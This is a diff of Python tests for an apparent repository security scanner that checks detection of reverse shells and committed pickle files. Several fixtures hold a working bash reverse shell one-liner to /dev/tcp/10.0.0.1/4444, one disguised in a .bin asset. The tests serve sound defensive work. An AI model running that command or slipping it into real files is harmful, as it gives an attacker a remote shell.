@@ -362,3 +362,13 @@ def test_snippet_stops_at_line_end(tmp_path):
     res = scan(tmp_path, {"x.sh": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\necho next\n"})
     for f in res.findings:
         assert "\\x0a" not in (f.detail or "") and "echo next" not in (f.detail or "")
+
+
+def test_binary_extension_polyglot_is_scanned(tmp_path):
+    res = scan(tmp_path, {"assets/logo.bin": "ID3=1\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n"})
+    assert ("Reverse shell (shell wired to /dev/tcp)", "assets/logo.bin:2") in ids(res, rpt.FAIL)
+
+
+def test_pickle_is_flagged(tmp_path):
+    res = scan(tmp_path, {"models/m.pkl": b"\x80\x04\x95" + b"\x00" * 50})
+    assert any(t.startswith("Committed pickle") for t, _ in ids(res, rpt.WARN))
